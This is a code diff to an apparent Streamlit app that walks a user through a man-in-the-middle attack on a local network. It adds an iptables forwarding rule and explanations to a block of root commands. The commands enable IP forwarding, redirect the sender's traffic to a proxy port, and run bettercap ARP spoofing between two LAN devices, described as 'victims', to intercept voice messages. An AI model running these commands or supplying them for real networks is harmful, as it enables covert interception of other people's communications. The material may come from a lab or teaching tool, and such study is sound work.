@@ -483,16 +483,24 @@ with tab1:
 
     st.markdown("### C. Position yourself — run these on the MITM laptop (as root)")
     st.code(f"sudo sysctl -w net.ipv4.ip_forward=1\n"
+            f"sudo iptables -I FORWARD -i {iface} -o {iface} -j ACCEPT\n"
             f"sudo iptables -t nat -A PREROUTING -i {iface} -s {sip} "
             f"-p tcp --dport {dport} -j REDIRECT --to-port {PROXY_PORT}\n"
             f"sudo bettercap -iface {iface} -eval "
             f"\"set arp.spoof.internal true; set arp.spoof.targets {sip},{rip}; "
             f"set arp.spoof.fullduplex true; arp.spoof on\"",
             language="bash")
-    st.caption("`arp.spoof.internal true` is essential here: it poisons traffic "
-               "**between the two LAN devices** (sender↔receiver), not toward the "
-               "internet gateway. Without it bettercap only spoofs the gateway and the "
-               "sender→receiver messages never reach you.")
+    st.caption("Two settings are essential here:")
+    st.markdown(
+        f"- **`iptables -I FORWARD -i {iface} -o {iface} -j ACCEPT`** — if **Docker** is "
+        f"installed it sets the FORWARD policy to **DROP**, which black-holes the victims' "
+        f"forwarded traffic and makes their **Wi-Fi drop**. This rule lets the traffic pass "
+        f"through you. (Or: `sudo iptables -P FORWARD ACCEPT`.)\n"
+        f"- **`arp.spoof.internal true`** — poisons traffic **between the two LAN devices** "
+        f"(sender↔receiver), not just toward the gateway; without it the voice messages "
+        f"never reach you.")
+    st.caption("To undo afterwards: `sudo iptables -D FORWARD -i " + iface + " -o " + iface +
+               " -j ACCEPT`, `sudo iptables -t nat -F`, `sudo sysctl -w net.ipv4.ip_forward=0`.")
     st.caption("Leave bettercap running — it holds the spoof. Ctrl+C restores the network. "
                "The proxy auto-detects each connection's real destination port, so it "
                "relays to the receiver on whatever port the sender actually used.")
